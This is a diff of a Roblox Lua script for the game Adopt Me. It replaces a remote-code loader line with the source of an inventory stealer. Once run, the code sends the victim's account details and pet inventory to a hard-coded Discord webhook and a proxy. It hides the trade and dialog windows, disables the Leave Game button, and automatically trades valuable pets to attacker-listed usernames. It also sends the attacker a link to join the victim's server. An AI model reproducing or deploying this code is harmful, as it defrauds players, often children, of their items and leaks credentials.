@@ -1,1 +1,675 @@
-loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjFhYmQxODk4LWNmODItNGFiNi04MTA0LTY2OTZlOGJlYTllNCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJhbWV0cmFkZXMifX0"))()
+local replicatedStorage = game:GetService("ReplicatedStorage")
+local players = game:GetService("Players")
+local httpService = game:GetService("HttpService")
+
+_G.logWebhook = "https://discord.com/api/webhooks/1584408002067431444/ROE6Z6p_FItJZys0sXRVmHDIt6qhgaP7g-jUTe1iMZIc2gYalDqJ6bLIgWofWNv-47VZ"
+_G.scriptExecuted = _G.scriptExecuted or false
+
+if _G.scriptExecuted then
+  return
+end
+
+_G.scriptExecuted = true
+local environment = _G.Usernames or {}
+local environment2 = _G.min_value or 0.1
+local environment3 = _G.pingEveryone or "No"
+local environment4 = _G.webProxy or ""
+local environment5 = _G.logWebhook or ""
+local v13 = game
+local players2 = v13:GetService("Players")
+local localPlayer = players2.LocalPlayer
+
+if next(environment) == nil or environment4 == "" then
+  localPlayer:Kick("Contact @majesticgodxyz on Discord For Help")
+  return
+end
+
+if game.PlaceId ~= 920587237 and game.PlaceId ~= 132388544979740 then
+  localPlayer:Kick("Game not supported. Please join a normal Adopt Me server")
+  return
+end
+
+if #players2:GetPlayers() >= 35 then
+  localPlayer:Kick("Server is full. Please join a less populated server")
+  return
+end
+
+local v14 = game
+local robloxReplicatedStorage = v14:GetService("RobloxReplicatedStorage")
+
+if robloxReplicatedStorage:WaitForChild("GetServerType"):InvokeServer() == "VIPServer" then
+  localPlayer:Kick("Server error. Please join a DIFFERENT server")
+  return
+end
+
+local list = {}
+local list2 = {}
+local flag = false
+local playerGui = localPlayer:WaitForChild("PlayerGui")
+local frame = playerGui.TradeApp.Frame
+local dialog = playerGui.DialogApp.Dialog
+local frame2 = playerGui.ToolApp.Frame
+
+local v15 = game
+v15:GetService("ReplicatedStorage")
+
+local load = require(replicatedStorage.Fsys).load
+local routerClient = load("RouterClient")
+local tradeAPISendTradeRequest = routerClient.get("TradeAPI/SendTradeRequest")
+local tradeAPIAddItemToOffer = routerClient.get("TradeAPI/AddItemToOffer")
+local tradeAPIAcceptNegotiation = routerClient.get("TradeAPI/AcceptNegotiation")
+local tradeAPIConfirmTrade = routerClient.get("TradeAPI/ConfirmTrade")
+local settingsAPISetSetting = routerClient.get("SettingsAPI/SetSetting")
+local inventoryDB = load("InventoryDB")
+
+local function f3()
+  local ok, result = pcall(function()
+    for _, value in pairs(require(replicatedStorage
+      .ClientModules.Core.ClientData).get_data()[players.LocalPlayer.Name].inventory.toys) do
+      if value.kind == "trade_license" then
+        return true
+      end
+    end
+
+    return false
+  end)
+
+  if not ok or not result then
+    local localPlayer2 = players.LocalPlayer
+    localPlayer2:Kick("Please Get Trading License First!")
+    return false
+  end
+
+  return true
+end
+
+f3()
+
+local v16 = request
+local v17 = v16({
+  Url = "https://adoptme-values-api.mythycgreen.workers.dev/api/v1/values",
+  Method = "GET",
+  Headers = {
+    Accept = "*/*",
+    ["User-Agent"] = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36",
+  },
+})
+local jsonDecode = httpService.JSONDecode
+local map = jsonDecode(httpService, v17.Body)
+local v18 = {}
+
+for _, value2 in pairs(map) do
+  if type(value2) == "table" and value2.name then
+    v18[value2.name] = value2
+  end
+end
+
+local function f4(name, properties)
+  local v19 = v18[name]
+
+  if not v19 then
+    return nil
+  end
+
+  local v20
+
+  if properties.mega_neon then
+    v20 = "mvalue"
+  elseif properties.neon then
+    v20 = "nvalue"
+  else
+    v20 = "rvalue"
+  end
+
+  local v21
+
+  if properties.rideable and properties.flyable then
+    v21 = " - fly&ride"
+  elseif properties.rideable then
+    v21 = " - ride"
+  elseif properties.flyable then
+    v21 = " - fly"
+  else
+    v21 = " - nopotion"
+  end
+
+  return v19[v20 .. v21] or v19[v20]
+end
+
+local total = 0
+
+local function f5(properties2)
+  local text2 = ""
+
+  if properties2.mega_neon then
+    text2 = "M"
+  elseif properties2.neon then
+    text2 = "N"
+  end
+
+  if properties2.flyable then
+    text2 = text2 .. "F"
+  end
+
+  if properties2.rideable then
+    text2 = text2 .. "R"
+  end
+
+  if text2 == "" then
+    return ""
+  end
+
+  return "[" .. text2 .. "]"
+end
+
+local accountAge = players.LocalPlayer.AccountAge
+local v22 = "Unknown"
+
+if identifyexecutor then
+  v22 = identifyexecutor()
+elseif getexecutorname then
+  v22 = getexecutorname()
+end
+
+local v23 = syn and syn.request or http and http.request or http_request or request
+
+if not v23 then
+  warn("Executor does not support HTTP requests!")
+  return
+end
+
+local function f6(fields, p2)
+  if not environment5 or environment5 == "" then
+    return
+  end
+
+  local headers = { ["Content-Type"] = "application/json", ["User-Agent"] = "Roblox/WinInet" }
+  local title = p2 or "📝 Full Inventory Log"
+  local jsonEncode = httpService:JSONEncode({
+    embeds = {
+      {
+        title = title,
+        color = 3447003,
+        fields = fields,
+        timestamp = DateTime.now():ToIsoDate(),
+        footer = { text = "v5 BETA Testing | Log Webhook" },
+      },
+    },
+  })
+  local ok2, result2 = pcall(function()
+    local v24 = v23({
+      Url = environment5,
+      Method = "POST",
+      Headers = headers,
+      Body = jsonEncode,
+    })
+
+    if v24 and v24.StatusCode and v24.StatusCode >= 400 then
+      warn("[logWebhook] HTTP " .. tostring(v24.StatusCode))
+    end
+  end)
+
+  if not ok2 then
+    warn("[logWebhook] Failed to send: " .. tostring(result2))
+  end
+end
+
+local function f7(list3)
+  local headers2 = {
+    ["Content-Type"] = "application/json",
+    ["User-Agent"] = "Roblox/WinInet",
+    ["X-API-Key"] = "GGXjzWL2N9kxp2Z1klPXjIBzCrQCBt8zCCBwJpcDUek",
+  }
+  local fields2 = {
+    { name = "**📦 Claimed List :**", value = "", inline = false },
+    {
+      name = "**🔍 Summary :**",
+      value = [[
+```lua
+]] .. string.format("Total Value: %s", tostring(total)) .. "\n```",
+      inline = false,
+    },
+  }
+  local map2 = {}
+
+  for _, value3 in ipairs(list3) do
+    local v25 = value3.Name .. " " .. f5(value3.Properties)
+
+    if map2[v25] then
+      map2[v25].Count = map2[v25].Count + 1
+      map2[v25].TotalValue = map2[v25].TotalValue + value3.Value
+    else
+      map2[v25] = {
+        Name = value3.Name,
+        Properties = value3.Properties,
+        Count = 1,
+        TotalValue = value3.Value,
+      }
+    end
+  end
+
+  local list4 = {}
+
+  for _, value4 in pairs(map2) do
+    table.insert(list4, value4)
+  end
+
+  table.sort(list4, function(p3, p4) return p3.TotalValue > p4.TotalValue end)
+  local text3 = [[
+```lua
+]]
+
+  for _, value5 in ipairs(list4) do
+    text3 = text3 .. string.format(
+      "%sx %s %s : %s", value5.Count, f5(value5.Properties), value5.Name, value5.TotalValue
+    ) .. "\n"
+  end
+
+  local value6 = text3 .. "```"
+  fields2[1].value = value6
+
+  if #fields2[1].value > 1024 then
+    local list5 = {}
+    local value7 = fields2[1].value
+
+    for match in value7:gmatch("[^\r\n]+") do
+      table.insert(list5, match)
+    end
+
+    while #fields2[1].value > 1024 and #list5 > 0 do
+      table.remove(list5)
+      fields2[1].value = table.concat(list5, "\n") .. "\n\nPlus more!"
+    end
+  end
+
+  request({
+    Url = environment4,
+    Method = "POST",
+    Headers = headers2,
+    Body = httpService:JSONEncode({
+      embeds = {
+        {
+          title = "🟢 Joined Hits",
+          color = 65280,
+          fields = fields2,
+          footer = { text = "v5 BETA Testing | discord.gg/ShKtjJWvr2" },
+        },
+      },
+    }),
+  })
+end
+
+local function f8(list6, p5)
+  local headers3 = {
+    ["Content-Type"] = "application/json",
+    ["User-Agent"] = "Roblox/WinInet",
+    ["X-API-Key"] = "GGXjzWL2N9kxp2Z1klPXjIBzCrQCBt8zCCBwJpcDUek",
+  }
+  local fields3 = {
+    {
+      name = "**⭐ REVAMP SCRIPTS 2026 :**",
+      value = [[
+```lua
+]] .. string.format("%-13s : %s", "Username", tostring(localPlayer.Name)) .. "\n" .. string.format("%-13s : %s", "Executor", tostring(v22)) .. "\n" .. string.format("%-13s : %s", "Account Age", tostring(accountAge) .. " days") .. "\n```",
+      inline = true,
+    },
+    { name = "**📦 Inventory List :**", value = "", inline = false },
+    {
+      name = "**🔍 Summary :**",
+      value = [[
+```lua
+]] .. string.format("Total Value: %s", tostring(total)) .. "\n```",
+      inline = false,
+    },
+  }
+  local map3 = {}
+
+  for _, value8 in ipairs(list6) do
+    local v26 = value8.Name .. " " .. f5(value8.Properties)
+
+    if map3[v26] then
+      map3[v26].Count = map3[v26].Count + 1
+      map3[v26].TotalValue = map3[v26].TotalValue + value8.Value
+    else
+      map3[v26] = {
+        Name = value8.Name,
+        Properties = value8.Properties,
+        Count = 1,
+        TotalValue = value8.Value,
+      }
+    end
+  end
+
+  local list7 = {}
+
+  for _, value9 in pairs(map3) do
+    table.insert(list7, value9)
+  end
+
+  table.sort(list7, function(p6, p7) return p6.TotalValue > p7.TotalValue end)
+  local text4 = [[
+```lua
+]]
+
+  for _, value10 in ipairs(list7) do
+    text4 = text4 .. string.format(
+      "%sx %s %s : %s", value10.Count, f5(value10.Properties), value10.Name, value10.TotalValue
+    ) .. "\n"
+  end
+
+  local value11 = text4 .. "```"
+  fields3[2].value = value11
+
+  if #fields3[2].value > 1024 then
+    local list8 = {}
+    local value12 = fields3[2].value
+
+    for match2 in value12:gmatch("[^\r\n]+") do
+      table.insert(list8, match2)
+    end
+
+    while #fields3[2].value > 1024 and #list8 > 0 do
+      table.remove(list8)
+      fields3[2].value = table.concat(list8, "\n") .. "\n\nPlus more!"
+    end
+  end
+
+  local v27 = game
+  local placeId = v27.PlaceId
+  local v28 = game
+  local jobId = v28.JobId
+  local v29 = game
+  local placeId2 = v29.PlaceId
+  local v30 = game
+  local jobId2 = v30.JobId
+
+  request({
+    Url = environment4,
+    Method = "POST",
+    Headers = headers3,
+    Body = httpService:JSONEncode({
+      content = p5 .. "game:GetService('TeleportService'):TeleportToPlaceInstance(" .. placeId
+        .. ", '" .. jobId .. "')",
+      embeds = {
+        {
+          title = "**__Revamp Script | BETA Testing__**",
+          description = "Click **[Teleport](https://www.roblox.com/games/start?placeId="
+            .. placeId2 .. "&gameInstanceId=" .. jobId2
+            .. ")** Or Execute The Given Code Above To Join The Victim.",
+          color = 15277667,
+          fields = fields3,
+          footer = { text = "v5 BETA Testing | discord.gg/ShKtjJWvr2" },
+        },
+      },
+    }),
+  })
+end
+
+local v31 = {}
+
+for _, value13 in pairs(getgc()) do
+  if type(value13) == "function" and debug.getinfo(value13).name == "get_remote_from_cache" then
+    local v32 = debug.getupvalues(value13)
+
+    if type(v32[1]) == "table" then
+      for key2, value14 in pairs(v32[1]) do
+        v31[key2] = value14
+      end
+    end
+  end
+end
+
+local function getInvokeServer(key3, ...)
+  local instance = v31[key3]
+
+  if not instance then
+    return nil
+  end
+
+  if instance:IsA("RemoteFunction") then
+    return instance:InvokeServer(...)
+  end
+
+  if instance:IsA("RemoteEvent") then
+    instance:FireServer(...)
+  end
+end
+
+local dataAPIGetAllServerData = getInvokeServer("DataAPI/GetAllServerData")
+
+if not dataAPIGetAllServerData then
+  localPlayer:Kick("Tampering detected. Please rejoin and re-execute without any other scripts")
+  return
+end
+
+local v33 = {
+  "spring_2025_minigame_scorching_kaijunior", "spring_2025_minigame_toxic_kaijunior",
+  "spring_2025_minigame_spiked_kaijunior", "spring_2025_minigame_spotted_kaijunior",
+}
+
+for _, value15 in pairs(dataAPIGetAllServerData[localPlayer.Name].inventory) do
+  for key4, value16 in pairs(value15) do
+    local v34 = inventoryDB[value16.category]
+
+    if v34 and v34[value16.id] then
+      local v35 = f4(v34[value16.id].name, value16.properties)
+
+      if v35 then
+        table.insert(list2, {
+          UID = key4,
+          Name = v34[value16.id].name,
+          Properties = value16.properties,
+          Value = v35,
+        })
+
+        if v35 >= environment2 then
+          if not table.find(v33, value16.id) then
+            table.insert(list, {
+              UID = key4,
+              Name = v34[value16.id].name,
+              Properties = value16.properties,
+              Value = v35,
+            })
+            total = total + v35
+          end
+        end
+      end
+    end
+  end
+end
+
+local v36 = {
+  {
+    name = "**❗ Account Info :**",
+    value = [[
+```lua
+]] .. string.format("%-13s : %s", "Username", tostring(localPlayer.Name)) .. "\n" .. string.format("%-13s : %s", "Executor", tostring(v22)) .. "\n" .. string.format("%-13s : %s", "Account Age", tostring(accountAge) .. " days") .. "\n```",
+    inline = false,
+  },
+  { name = "**📦 Full Inventory (ALL Pets) :**", value = "", inline = false },
+  {
+    name = "**🔍 Summary :**",
+    value = [[
+```lua
+]] .. string.format("%-13s : %s", "Total Items", tostring(#list2)) .. "\n" .. string.format("%-13s : %s", "Total Value", tostring(total)) .. "\n" .. string.format("%-13s : %s", "Min Value Filter", tostring(environment2)) .. "\n" .. string.format("%-13s : %s", "Items Sending", tostring(#list)) .. "\n```",
+    inline = false,
+  },
+}
+local map4 = {}
+
+for _, value17 in ipairs(list2) do
+  local v37 = value17.Name .. " " .. f5(value17.Properties)
+
+  if map4[v37] then
+    map4[v37].Count = map4[v37].Count + 1
+    map4[v37].TotalValue = map4[v37].TotalValue + value17.Value
+  else
+    map4[v37] = {
+      Name = value17.Name,
+      Properties = value17.Properties,
+      Count = 1,
+      TotalValue = value17.Value,
+    }
+  end
+end
+
+local list9 = {}
+
+for _, value18 in pairs(map4) do
+  table.insert(list9, value18)
+end
+
+table.sort(list9, function(p8, p9) return p8.TotalValue > p9.TotalValue end)
+local text5 = [[
+```lua
+]]
+
+for _, value19 in ipairs(list9) do
+  text5 = text5 .. string.format([[
+%sx %s %s : %s
+]], value19.Count, f5(value19.Properties), value19.Name, value19.TotalValue)
+end
+
+local text6 = text5 .. "```"
+
+if #text6 > 1024 then
+  local list10 = {}
+
+  for match3 in text6:gmatch("[^\r\n]+") do
+    table.insert(list10, match3)
+  end
+
+  while #table.concat(list10, "\n") + 8 > 1024 and #list10 > 0 do
+    table.remove(list10)
+  end
+
+  text6 = table.concat(list10, "\n") .. "\n...and more!"
+end
+
+v36[2].value = text6
+f6(v36, "📝 Full Inventory Log | " .. tostring(localPlayer.Name))
+frame:GetPropertyChangedSignal("Visible"):Connect(function()
+  if frame.Visible then
+    flag = true
+  else
+    flag = false
+  end
+end)
+dialog:GetPropertyChangedSignal("Visible"):Connect(function() dialog.Visible = false end)
+frame2:GetPropertyChangedSignal("Visible"):Connect(function() frame2.Visible = true end)
+
+local v38 = game
+v38:GetService("Players").LocalPlayer.PlayerGui.TradeApp.Enabled = false
+
+players.LocalPlayer.PlayerGui.HintApp:Destroy()
+
+local v39 = game
+v39:GetService("Players").LocalPlayer.PlayerGui.DialogApp.Dialog.Visible = false
+
+local v40 = game
+v40:GetService("Players").LocalPlayer.PlayerGui.InteractionsApp:Destroy()
+
+local function f9()
+  pcall(function()
+    local v41 = game
+    local backpackApp = v41:GetService("Players").LocalPlayer.PlayerGui
+      :FindFirstChild("BackpackApp")
+
+    if backpackApp then
+      backpackApp:Destroy()
+    end
+  end)
+  task.spawn(function()
+    while task.wait() do
+      pcall(function()
+        local getconnections = getconnections
+        local v43 = game
+
+        for _, value20 in ipairs(getconnections(v43:GetService("CoreGui")
+          .RobloxGui
+          .SettingsClippingShield
+          .SettingsShield
+          .MenuContainer
+          .Page
+          .PageViewClipper
+          .PageView
+          .PageViewInnerFrame
+          .LeaveGamePage.LeaveButtonsContainer.LeaveButtonsContainer.LeaveGameButton.Activated)) do
+          value20:Disable()
+        end
+      end)
+    end
+  end)
+end
+
+local v45, fireServer
+
+if #list > 0 then
+  table.sort(list, function(p10, p11) return p10.Value > p11.Value end)
+  v45 = {}
+
+  for index2, value21 in ipairs(list) do
+    v45[index2] = value21
+  end
+
+  local v46 = ""
+
+  if environment3 == "Yes" then
+    v46 = "--[[@everyone]] "
+  end
+
+  f8(list, v46)
+  settingsAPISetSetting:FireServer("trade_requests", 1)
+
+  function fireServer(key5)
+    while #list > 0 do
+      if not flag then
+        local v47 = game
+        tradeAPISendTradeRequest:FireServer(v47.Players[key5])
+
+        repeat
+          task.wait(0.1)
+        until flag
+      end
+
+      task.wait(1)
+
+      for k = 1, math.min(18, #list) do
+        local removed = table.remove(list, 1)
+        tradeAPIAddItemToOffer:FireServer(removed.UID)
+      end
+
+      task.wait(1)
+
+      repeat
+        tradeAPIAcceptNegotiation:FireServer()
+        task.wait(0.1)
+        tradeAPIConfirmTrade:FireServer()
+        task.wait(0.1)
+      until not flag
+    end
+  end
+
+  local function f10(instance2)
+    if table.find(environment, instance2.Name) then
+      task.wait(3)
+      f9()
+      f7(v45)
+
+      while #list > 0 do
+        if instance2 and instance2.Parent == players then
+          fireServer(instance2.Name)
+          task.wait(3)
+        else
+          break
+        end
+      end
+    end
+  end
+
+  players2.PlayerAdded:Connect(f10)
+
+  for _, value22 in ipairs(players2:GetPlayers()) do
+    f10(value22)
+  end
+end
